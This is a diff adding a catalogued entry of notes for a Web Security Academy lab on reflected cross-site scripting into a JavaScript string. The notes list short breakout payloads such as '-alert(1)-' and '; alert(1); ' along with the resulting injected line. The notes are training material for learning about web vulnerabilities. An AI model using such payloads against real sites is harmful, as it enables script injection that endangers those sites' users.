@@ -1,0 +1,29 @@
+id: wsa/xss/lab-09/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-09/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-09/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 9889738115e8eb309691e140d513d80481b06c0aa75a17811b6fd8c7f3a7fb7e
+ingest_hash: d8323f827bd0ea360636597a631ff2652607bdca51ae58df100d05c2119ec078
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #9 - Reflected XSS into a JavaScript string with angle brackets HTML encoded
+
+  Target Goal - Exploit the reflected XSS vulnerability to call the alert function.
+
+  Analysis:
+
+  var searchTerms = ''-alert(1)-'';
+
+  '; alert(1); '
+
+  '-alert(1)-'
